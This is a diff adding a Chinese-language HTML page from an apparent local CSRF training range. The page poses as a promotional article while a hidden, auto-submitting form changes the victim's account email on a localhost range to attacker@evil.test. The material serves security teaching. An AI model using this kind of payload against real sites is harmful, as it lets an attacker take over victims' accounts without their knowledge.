@@ -1,0 +1,52 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>今日精选 · 内部优惠</title>
+  <style>
+    body { margin: 0; font-family: "Segoe UI", "Microsoft YaHei UI", sans-serif; background: #f6f1e8; color: #34281b; }
+    main { max-width: 680px; margin: 48px auto; padding: 0 22px; }
+    .card { background: #fff; border: 1px solid #e8dfd0; border-radius: 14px; padding: 34px 32px; box-shadow: 0 8px 24px rgba(80, 54, 24, .08); }
+    h1 { margin: 0 0 10px; font-size: 30px; line-height: 1.25; }
+    p { line-height: 1.75; color: #64513c; }
+    .status { margin-top: 22px; padding: 14px 16px; border-radius: 10px; background: #fff7e8; border: 1px solid #f0d9ae; color: #7a5316; font-size: 14px; }
+    code { background: #f6f1e8; border-radius: 4px; padding: 2px 6px; font-size: 12px; }
+    .foot { margin-top: 18px; color: #98846e; font-size: 12px; }
+  </style>
+</head>
+<body>
+  <main>
+    <div class="card">
+      <h1>今日精选 · 内部优惠</h1>
+      <p>这是一张模拟攻击者托管在控制台上的恶意页面。它看起来只是一篇普通的优惠文章，但页面里藏着一段自动提交的表单。</p>
+      <p>请先在新标签页登录星港科技靶场（<code>http://127.0.0.1:8401/login</code>），然后回到或刷新本页面。</p>
+      <div class="status" id="status">正在准备请求…</div>
+      <p class="foot">这是断界靶场 CSRF 关卡的一部分，仅用于本地学习。</p>
+    </div>
+  </main>
+
+  <!-- 隐藏的 iframe：表单提交后的响应会落在这里，攻击者不需要读取它 -->
+  <iframe name="csrf-sink" title="csrf-sink" hidden></iframe>
+
+  <!-- 自动提交的 CSRF 表单：没有 CSRF Token，只依赖浏览器自动携带的会话 Cookie -->
+  <form id="csrf-form" method="POST" target="csrf-sink" style="display:none">
+    <input type="hidden" name="email" value="attacker@evil.test">
+  </form>
+
+  <script>
+    (function () {
+      var form = document.getElementById('csrf-form');
+      var status = document.getElementById('status');
+      form.action = location.protocol + '//' + location.hostname + ':8401/api/account/email';
+      status.textContent = '页面已加载，正在向账号中心提交邮箱变更请求…';
+      setTimeout(function () {
+        form.submit();
+        setTimeout(function () {
+          status.textContent = '请求已提交。请回到星港科技靶场的 /account 页面查看邮箱是否被改为 attacker@evil.test。';
+        }, 800);
+      }, 600);
+    })();
+  </script>
+</body>
+</html>
